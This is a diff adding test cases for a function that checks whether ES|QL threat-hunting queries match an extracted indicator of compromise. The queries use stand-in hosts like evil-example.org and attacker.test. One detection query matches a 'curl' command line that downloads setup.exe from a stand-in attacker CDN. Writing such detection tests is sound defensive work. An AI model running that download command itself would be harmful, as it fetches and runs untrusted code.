@@ -948,6 +948,16 @@ describe('esqlHuntsExtractedIoc', () => {
         `${FROM} dns.question.name == "notevil-example.org"`,
         `${FROM} dns.question.name LIKE "*evil-example.organic*"`,
       ],
+      'an indicator that a hostname character continues': [
+        `${FROM} url.full LIKE "*://evil-example.org.attacker.test/*"`,
+        `${FROM} url.full LIKE "*://evil-example.org-attacker.test/*"`,
+        `${FROM} url.full LIKE "*://attacker-evil-example.org/*"`,
+        `${FROM} url.full LIKE "*://evil-example.org.attacker.test"`,
+        `${FROM} url.full RLIKE ".*://evil-example\\\\.org\\\\.attacker\\\\.test/.*"`,
+        `${FROM} url.full RLIKE "^https://evil-example\\\\.org\\\\.attacker\\\\.test$"`,
+        `${FROM} dns.question.name == "evil-example.org.attacker.test"`,
+        `${FROM} process.command_line == "ping -c 1 evil-example.org.attacker.test"`,
+      ],
       'a pattern that lets the indicator grow': [
         `${FROM} url.full LIKE "*evil-example.org*"`,
         `${FROM} url.full LIKE "evil-example.org*"`,
@@ -995,6 +1005,10 @@ describe('esqlHuntsExtractedIoc', () => {
         `${FROM} url.full RLIKE "^evil-example\\\\.org$"`,
         `${FROM} url.full RLIKE ".*://evil-example\\\\.org/.*"`,
         `${FROM} url.full RLIKE "evil-example\\\\.org|^evil-example\\\\.org$"`,
+        `${FROM} url.full LIKE "*://evil-example.org"`,
+        `${FROM} url.full LIKE "*\\"evil-example.org\\" *"`,
+        `${FROM} url.full LIKE "*://evil-example.org:8080/*"`,
+        `${FROM} url.full RLIKE ".*\\"evil-example\\\\.org\\".*"`,
       ],
       'a phrase that carries a whole indicator': [
         `${FROM} MATCH_PHRASE(process.command_line, "curl https://cdn.evil-example.net/update/setup.exe")`,
